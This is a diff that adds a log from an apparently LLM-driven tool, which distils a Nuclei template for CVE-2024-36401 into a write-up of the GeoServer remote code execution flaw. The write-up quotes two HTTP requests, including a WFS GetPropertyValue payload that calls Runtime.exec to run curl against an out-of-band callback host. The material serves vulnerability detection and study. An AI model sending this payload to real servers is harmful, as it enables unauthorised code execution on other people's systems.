@@ -1,0 +1,60 @@
+2026-08-07 10:16:04,878 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/183c7b48f5ce496c54f019e9d4524a80ef0d235e/http/cves/2024/CVE-2024-36401.yaml...
+2026-08-07 10:16:19,033 - INFO     - Found CVE ID(s): CVE-2024-36401
+2026-08-07 10:16:19,259 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 10:16:22,873 - INFO     - Distilled thought-template:
+### Vulnerability Class: Remote Code Execution in GeoServer prior to 2.25.1, 2.24.3, and 2.23.5 (CVE-2024-36401)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the unsafe evaluation of user-supplied input (specifically property names and OGC request parameters) as XPath expressions. This allows unauthenticated attackers to inject and execute arbitrary Java code or system commands through expression evaluation engines present in default installations.
+
+**Attack Pattern / Methodology**:
+- **Endpoint Discovery**: The attacker first queries a public-facing endpoint (such as the MapPreviewPage) to dynamically extract valid internal identifiers or layer names (`typeNames`) required for subsequent OGC requests.
+- **Parameter Injection**: The attacker leverages OpenGIS Consortium (OGC) request parameters—specifically within the Web Feature Service (WFS) protocol (`GetPropertyValue` requests)—to target property evaluation mechanisms.
+- **Expression Evaluation / Code Execution**: By supplying a crafted `valueReference` parameter containing Java runtime execution constructs (e.g., invoking `java.lang.Runtime.getRuntime().exec()`), the application unsafely evaluates the input, leading to Remote Code Execution.
+
+**Detection / Verification Strategy**:
+- **Out-of-Band (OOB) Interaction**: Send a crafted HTTP GET request to the WFS endpoint with a malicious `valueReference` payload containing an OOB testing mechanism (such as a `curl` command pointing to an `interactsh` or collaborator URL).
+- **Response Validation**: Monitor for incoming DNS or HTTP callbacks to confirm command execution, and check that the response returns an appropriate content type (e.g., `application/xml`).
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates a two-step flow to exploit CVE-2024-36401:
+
+1. **Step 1 (Information Gathering):** Retrieves a valid layer name (`typename`) from the MapPreviewPage.
+```yaml
+  - raw:
+      - |
+        GET /geoserver/web/wicket/bookmarkable/org.geoserver.web.demo.MapPreviewPage HTTP/1.1
+        Host: {{Hostname}}
+
+    host-redirects: true
+    extractors:
+      - type: regex
+        name: typename
+        part: body
+        group: 1
+        regex:
+          - typeName=([^&\]]+)
+        internal: true
+```
+
+2. **Step 2 (RCE Payload Delivery):** Uses the extracted `typename` in a WFS `GetPropertyValue` request, passing a malicious `valueReference` parameter that executes a system command (`curl` to an out-of-band listener):
+```yaml
+  - raw:
+      - |
+        @timeout 20s
+        GET /geoserver/wfs?service=WFS&version=2.0.0&request=GetPropertyValue&typeNames={{name}}&valueReference=exec(java.lang.Runtime.getRuntime(),'curl+{{interactsh-url}}') HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
+
+      - type: word
+        part: content_type
+        words:
+          - "application/xml"
+```
+
+This works because the GeoServer backend interprets the string passed to `valueReference` as an expression context capable of invoking Java runtime methods (`java.lang.Runtime.getRuntime()`), directly mapping user input to OS-level execution without adequate sandboxing or input sanitization.
